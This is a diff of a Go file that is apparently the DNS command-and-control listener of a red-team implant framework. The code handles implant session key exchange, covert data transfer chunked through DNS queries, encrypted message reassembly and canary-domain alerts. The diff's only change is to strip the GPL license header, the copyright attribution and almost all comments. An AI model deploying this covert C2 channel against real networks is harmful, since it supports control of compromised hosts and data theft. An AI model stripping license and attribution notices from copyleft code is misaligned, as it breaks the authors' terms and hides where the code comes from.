@@ -1,36 +1,5 @@
 package c2
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2021  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-
-	------------------------------------------------------------------------
-
-	We've put a little effort to making the server at least not super easily fingerprintable,
-	though I'm guessing it's also still not super hard to do. The server must receive a valid
-	protobuf and contain a 24-bit "dns session ID" (16777216 possible values), and a 8 bit
-	"message ID." 16,777,216 can probably be bruteforced but it'll at least be slow.
-
-	DNS command and control outline:
-		1. Implant generates a random DNS Session ID and sends an INIT (Age key exchange)
-		2. DNS server validates INIT and allocates session state
-		3. Requests with valid DNS session IDs enable the server to respond with CRC32 responses
-		4. Implant establishes encrypted session
-
-*/
 
 import (
 	"bytes"
@@ -60,40 +29,33 @@ import (
 )
 
 const (
-	// Little endian
-	sessionIDBitMask = 0x00ffffff // Bitwise mask to get the dns session ID
-	messageIDBitMask = 0xff000000 // Bitwise mask to get the message ID
+	sessionIDBitMask = 0x00ffffff
+	messageIDBitMask = 0xff000000
 
 	defaultMaxTXTLength = 254
 
-	// Upper bound on unauthenticated init reassembly state. INIT is split across multiple
-	// DNS queries, so we cap the number of pending init messages to avoid unbounded memory use.
 	defaultMaxPendingDNSInits = 1024
 
-	// Pending INIT messages are expected to complete quickly. If they don't, expire them.
 	defaultPendingDNSInitTTL        = 2 * time.Minute
 	defaultPendingDNSInitGCInterval = 30 * time.Second
 
-	// INIT carries only key-exchange material and should remain small.
 	defaultMaxDNSInitSize = 16 * 1024
 )
 
 var (
 	dnsLog                = log.NamedLogger("c2", "dns")
-	implantBase64         = encoders.Base64{} // Implant's version of base64 with custom alphabet
+	implantBase64         = encoders.Base64{}
 	ErrInvalidMsg         = errors.New("invalid dns message")
 	ErrNoOutgoingMessages = errors.New("no outgoing messages")
 	ErrMsgTooLong         = errors.New("too much data to encode")
 	ErrMsgTooShort        = errors.New("too little data to encode")
 )
 
-// StartDNSListener - Start a DNS listener
 func StartDNSListener(bindIface string, lport uint16, domains []string, canaries bool) *PhantomDNSServer {
-	// StartPivotListener()
 	server := &PhantomDNSServer{
 		server:       &dns.Server{Addr: fmt.Sprintf("%s:%d", bindIface, lport), Net: "udp"},
-		sessions:     &sync.Map{}, // DNS Session ID -> DNSSession
-		messages:     &sync.Map{}, // In progress message streams
+		sessions:     &sync.Map{},
+		messages:     &sync.Map{},
 		TTL:          0,
 		MaxTXTLength: defaultMaxTXTLength,
 	}
@@ -109,14 +71,13 @@ func StartDNSListener(bindIface string, lport uint16, domains []string, canaries
 	return server
 }
 
-// DNSSession - Holds DNS session information
 type DNSSession struct {
 	ID          uint32
 	ImplantConn *core.ImplantConnection
 	CipherCtx   *cryptography.CipherContext
 
 	Created  time.Time
-	lastSeen atomic.Int64 // unix nanos
+	lastSeen atomic.Int64
 
 	dnsIdMsgIdMap   map[uint32]uint32
 	outgoingMsgIDs  []uint32
@@ -141,7 +102,6 @@ func (s *DNSSession) nextMsgID() uint32 {
 	return s.msgID(s.msgCount % 255)
 }
 
-// StageOutgoingEnvelope - Stage an outgoing envelope
 func (s *DNSSession) StageOutgoingEnvelope(envelope *phantompb.Envelope) error {
 	dnsLog.Debugf("Staging outgoing envelope %v", envelope)
 	plaintext, err := proto.Marshal(envelope)
@@ -164,8 +124,6 @@ func (s *DNSSession) StageOutgoingEnvelope(envelope *phantompb.Envelope) error {
 	return nil
 }
 
-// PopOutgoingMsgID - Pop the next outgoing message ID, FIFO
-// returns msgID, len, err
 func (s *DNSSession) PopOutgoingMsgID(msg *dnspb.DNSMessage) (uint32, uint32, error) {
 	s.outgoingMutex.Lock()
 	defer s.outgoingMutex.Unlock()
@@ -178,12 +136,10 @@ func (s *DNSSession) PopOutgoingMsgID(msg *dnspb.DNSMessage) (uint32, uint32, er
 	if !ok {
 		return 0, 0, errors.New("no buffer for msg id")
 	}
-	//Necessary for any race conditions for resolvers that send out multiple identical requests
 	s.dnsIdMsgIdMap[msg.ID] = msgID
 	return msgID, uint32(len(ciphertext)), nil
 }
 
-// OutgoingRead - Read request from implant
 func (s *DNSSession) OutgoingRead(msgID uint32, start uint32, stop uint32) ([]byte, error) {
 	s.outgoingMutex.RLock()
 	defer s.outgoingMutex.RUnlock()
@@ -200,15 +156,12 @@ func (s *DNSSession) OutgoingRead(msgID uint32, start uint32, stop uint32) ([]by
 	return readBuf, nil
 }
 
-// ClearOutgoingEnvelope - Clear an outgoing envelope this will generally, but not always,
-// be the first value in the list
 func (s *DNSSession) ClearOutgoingEnvelope(msgID uint32) {
 	s.outgoingMutex.Lock()
 	defer s.outgoingMutex.Unlock()
 	delete(s.outgoingBuffers, msgID)
 }
 
-// IncomingPendingEnvelope - Get a pending message linked list, creates one if it doesn't exist
 func (s *DNSSession) IncomingPendingEnvelope(msgID uint32, size uint32) *PendingEnvelope {
 	s.incomingMutex.Lock()
 	defer s.incomingMutex.Unlock()
@@ -226,20 +179,18 @@ func (s *DNSSession) IncomingPendingEnvelope(msgID uint32, size uint32) *Pending
 	return pendingMsg
 }
 
-// ForwardCompletedEnvelope - Reassembles and forwards envelopes to core
 func (s *DNSSession) ForwardCompletedEnvelope(msgID uint32, pending *PendingEnvelope) {
 	defer recoverAndLogPanic(dnsLog.Errorf, "dns ForwardCompletedEnvelope")
 
 	dnsLog.Debugf("[dns] dns session id: %d, msg id: %d completed message", s.ID, msgID)
 	s.incomingMutex.Lock()
-	delete(s.incomingEnvelopes, msgID) // Remove pending message
+	delete(s.incomingEnvelopes, msgID)
 	s.incomingMutex.Unlock()
 	data, err := pending.Reassemble()
 	if err != nil {
 		dnsLog.Errorf("Failed to reassemble message %d: %s", msgID, err)
 		return
 	}
-	// dnsLog.Debugf("[dns] decrypt: %v", data)
 	plaintext, err := s.CipherCtx.Decrypt(data)
 	if err != nil {
 		dnsLog.Errorf("Failed to decrypt message %d: %s", msgID, err)
@@ -268,7 +219,6 @@ func (s *DNSSession) ForwardCompletedEnvelope(msgID uint32, pending *PendingEnve
 	}
 }
 
-// PendingEnvelope - Holds data related to a pending incoming message
 type PendingEnvelope struct {
 	Size     uint32
 	received uint32
@@ -277,16 +227,12 @@ type PendingEnvelope struct {
 	complete bool
 }
 
-// pendingInit tracks the reassembly state for an INIT message (which may arrive
-// split across multiple DNS queries).
 type pendingInit struct {
 	Created  time.Time
 	Envelope *PendingEnvelope
 }
 
-// Reassemble - Reassemble a completed message
 func (p *PendingEnvelope) Reassemble() ([]byte, error) {
-	// There's some weird race here with a nil pointer
 	p.mutex.Lock()
 	defer p.mutex.Unlock()
 	if !p.complete {
@@ -300,10 +246,7 @@ func (p *PendingEnvelope) Reassemble() ([]byte, error) {
 	if 1 < len(keys) {
 		sort.Slice(keys, func(i, j int) bool { return keys[i] < keys[j] })
 	}
-	// dnsLog.Debugf("[dns] reassemble from: %v", keys)
 	for _, k := range keys {
-		// dnsLog.Debugf("[dns] reassemble %d (%d->%d): %d bytes",
-		// 	index, len(buffer), len(buffer)+len(p.messages[k]), len(p.messages[k]))
 		buffer = append(buffer, p.messages[k]...)
 	}
 	if len(buffer) != int(p.Size) {
@@ -312,16 +255,13 @@ func (p *PendingEnvelope) Reassemble() ([]byte, error) {
 	return buffer, nil
 }
 
-// Insert - Pending message, returns true if message is complete
 func (p *PendingEnvelope) Insert(dnsMsg *dnspb.DNSMessage) bool {
 	p.mutex.Lock()
 	defer p.mutex.Unlock()
 	if p.complete {
-		return false // Already complete
+		return false
 	}
 	p.messages[dnsMsg.Start] = bytes.NewBuffer(dnsMsg.Data).Bytes()
-	// dnsLog.Debugf("[dns] msg id: %d, %d->%d, recv: %d of %d",
-	// 	dnsMsg.ID, dnsMsg.Start, int(dnsMsg.Start)+len(dnsMsg.Data), p.received, p.Size)
 
 	total := uint32(0)
 	for k := range p.messages {
@@ -329,15 +269,10 @@ func (p *PendingEnvelope) Insert(dnsMsg *dnspb.DNSMessage) bool {
 	}
 	p.received = total
 	p.complete = p.received >= p.Size
-	// if p.complete {
-	// 	dnsLog.Debugf("[dns] message complete %d of %d", p.received, p.Size)
-	// }
 	return p.complete
 }
 
-// --------------------------- DNS SERVER ---------------------------
 
-// PhantomDNSServer - DNS server implementation
 type PhantomDNSServer struct {
 	server       *dns.Server
 	sessions     *sync.Map
@@ -351,7 +286,6 @@ type PhantomDNSServer struct {
 	gcDone       chan struct{}
 }
 
-// Shutdown - Shutdown the DNS server
 func (s *PhantomDNSServer) Shutdown() error {
 	s.gcStopOnce.Do(func() {
 		if s.gcStop != nil {
@@ -364,13 +298,11 @@ func (s *PhantomDNSServer) Shutdown() error {
 	return s.server.Shutdown()
 }
 
-// ListenAndServe - Listen for DNS requests and respond
 func (s *PhantomDNSServer) ListenAndServe() error {
 	return s.server.ListenAndServe()
 }
 
 func (s *PhantomDNSServer) startInitGC() {
-	// Tests construct PhantomDNSServer directly; only start GC for real listeners.
 	if s.gcStop != nil {
 		return
 	}
@@ -421,10 +353,6 @@ func (s *PhantomDNSServer) gcPendingInits() {
 	}
 }
 
-// ---------------------------
-// DNS Handler
-// ---------------------------
-// Handles all DNS queries, first we determine if the query is C2 or a canary
 func (s *PhantomDNSServer) HandleDNSRequest(domains []string, canaries bool, writer dns.ResponseWriter, req *dns.Msg) {
 	defer recoverAndLogPanic(dnsLog.Errorf, "dns HandleDNSRequest")
 
@@ -448,8 +376,6 @@ func (s *PhantomDNSServer) HandleDNSRequest(domains []string, canaries bool, wri
 		resp = s.handleCanary(req)
 	}
 	if resp != nil {
-		// These responses often have near-max-length QNAMEs. Enable compression to
-		// keep UDP responses under the minimum DNS message size limits.
 		resp.Compress = true
 		writer.WriteMsg(resp)
 	} else {
@@ -457,7 +383,6 @@ func (s *PhantomDNSServer) HandleDNSRequest(domains []string, canaries bool, wri
 	}
 }
 
-// Returns true if the requested domain is a c2 subdomain, and the domain it matched with
 func (s *PhantomDNSServer) isC2SubDomain(domains []string, reqDomain string) (bool, string) {
 	for _, parentDomain := range domains {
 		if dns.IsSubDomain(parentDomain, reqDomain) {
@@ -469,9 +394,6 @@ func (s *PhantomDNSServer) isC2SubDomain(domains []string, reqDomain string) (bo
 	return false, ""
 }
 
-// The query is C2, pass to the appropriate record handler this is done
-// so the record handler can encode the response based on the type of
-// record that was requested
 func (s *PhantomDNSServer) handleC2(domain string, req *dns.Msg) *dns.Msg {
 	subdomain := req.Question[0].Name[:len(req.Question[0].Name)-len(domain)]
 	dnsLog.Debugf("[dns] processing req for subdomain = %s", subdomain)
@@ -481,13 +403,10 @@ func (s *PhantomDNSServer) handleC2(domain string, req *dns.Msg) *dns.Msg {
 		return s.nameErrorResp(req)
 	}
 
-	// INIT can be called without an existing server-side session. The server only
-	// stores session state after validating the key exchange.
 	if msg.Type == dnspb.DNSMessageType_INIT {
 		return s.handleDNSSessionInit(domain, msg, checksum, req)
 	}
 
-	// All other handlers require a valid dns session ID
 	sessionValue, ok := s.sessions.Load(msg.ID & sessionIDBitMask)
 	if !ok {
 		dnsLog.Warnf("[dns] session not found for id %v (%v)", msg.ID, msg.ID&sessionIDBitMask)
@@ -497,7 +416,6 @@ func (s *PhantomDNSServer) handleC2(domain string, req *dns.Msg) *dns.Msg {
 		session.touch(time.Now())
 	}
 
-	// Msg Type -> Handler
 	switch msg.Type {
 	case dnspb.DNSMessageType_NOP:
 		return s.handleNOP(domain, msg, checksum, req)
@@ -513,9 +431,6 @@ func (s *PhantomDNSServer) handleC2(domain string, req *dns.Msg) *dns.Msg {
 	return nil
 }
 
-// Parse subdomain as data and calculate the CRC32 checksum, I decided to add the
-// checksum calculation here to ensure that no one accidentally calculates the crc32
-// of the plaintext data (that would be very bad).
 func (s *PhantomDNSServer) decodeSubdata(subdomain string) (*dnspb.DNSMessage, uint32, error) {
 	subdata := strings.ToLower(strings.Join(strings.Split(subdomain, "."), ""))
 	dnsLog.Debugf("subdata = %s", subdata)
@@ -560,7 +475,6 @@ func (s *PhantomDNSServer) accumulateInitData(msg *dnspb.DNSMessage) ([]byte, bo
 	}
 	pendingValue, loaded := s.messages.Load(msg.ID)
 	if !loaded {
-		// Enforce a hard cap on pending INIT messages to prevent unbounded allocation.
 		next := s.pendingInits.Add(1)
 		if int64(defaultMaxPendingDNSInits) > 0 && next > int64(defaultMaxPendingDNSInits) {
 			s.pendingInits.Add(-1)
@@ -579,7 +493,6 @@ func (s *PhantomDNSServer) accumulateInitData(msg *dnspb.DNSMessage) ([]byte, bo
 		}
 		actual, loaded := s.messages.LoadOrStore(msg.ID, pendingValue)
 		if loaded {
-			// Another goroutine won the race. Roll back our pending counter.
 			s.pendingInits.Add(-1)
 			pendingValue = actual
 		}
@@ -629,7 +542,6 @@ func (s *PhantomDNSServer) handleDNSSessionInit(domain string, msg *dnspb.DNSMes
 		return s.refusedErrorResp(req)
 	}
 	if existing, ok := s.sessions.Load(sessionID); ok {
-		// Defensive: INIT should only be called once per session ID.
 		if dnsSession, ok := existing.(*DNSSession); ok && dnsSession != nil && dnsSession.CipherCtx != nil {
 			dnsLog.Warnf("[session init] session is already initialized")
 			return s.refusedErrorResp(req)
@@ -852,7 +764,6 @@ func (s *PhantomDNSServer) handleDataFromImplant(domain string, msg *dnspb.DNSMe
 		switch q.Qtype {
 		case dns.TypeA:
 			resp.Authoritative = true
-			// resp.RecursionAvailable = complete
 			respBuf := make([]byte, 4)
 			binary.LittleEndian.PutUint32(respBuf, checksum)
 			a := &dns.A{
@@ -878,7 +789,6 @@ func (s *PhantomDNSServer) handleDataToImplant(domain string, msg *dnspb.DNSMess
 	}
 
 	respData, _ := proto.Marshal(&dnspb.DNSMessage{
-		// Type:  dnspb.DNSMessageType_DATA_TO_IMPLANT,
 		Start: msg.Start,
 		Data:  data,
 	})
@@ -987,18 +897,13 @@ func (s *PhantomDNSServer) handleNOP(domain string, msg *dnspb.DNSMessage, check
 	return resp
 }
 
-// ---------------------------
-// Canary Record Handler
-// ---------------------------
-// Canary -> valid? -> trigger alert event
 func (s *PhantomDNSServer) handleCanary(req *dns.Msg) *dns.Msg {
-	// Don't block, return error as fast as possible
 	go func() {
 		defer recoverAndLogPanic(dnsLog.Errorf, "dns handleCanary")
 
 		reqDomain := strings.ToLower(req.Question[0].Name)
 		if !strings.HasSuffix(reqDomain, ".") {
-			reqDomain += "." // Ensure we have the FQDN
+			reqDomain += "."
 		}
 		canary, err := db.CanaryByDomain(reqDomain)
 		if err != nil {
@@ -1008,7 +913,6 @@ func (s *PhantomDNSServer) handleCanary(req *dns.Msg) *dns.Msg {
 		if canary != nil {
 			dnsLog.Warnf("DNS canary tripped for '%s'", canary.ImplantName)
 			if !canary.Triggered {
-				// Defer publishing the event until we're sure the db is sync'd
 				defer core.EventBroker.Publish(core.Event{
 					Session: &core.Session{
 						Name: canary.ImplantName,
@@ -1027,8 +931,6 @@ func (s *PhantomDNSServer) handleCanary(req *dns.Msg) *dns.Msg {
 	return s.nameErrorResp(req)
 }
 
-// DNSSessionIDs are public and identify a stream of DNS requests
-// the lower 8 bits are the message ID so we chop them off
 func dnsSessionID() uint32 {
 	randBuf := make([]byte, 4)
 	for {
@@ -1051,8 +953,6 @@ func splitToChunks(data []byte, chunkSize int) [][]byte {
 	for i := 0; i < len(data); i += chunkSize {
 		end := i + chunkSize
 
-		// If end is greater than the length of the data,
-		// adjust it to be the length of data to avoid slicing beyond.
 		if end > len(data) {
 			end = len(data)
 		}
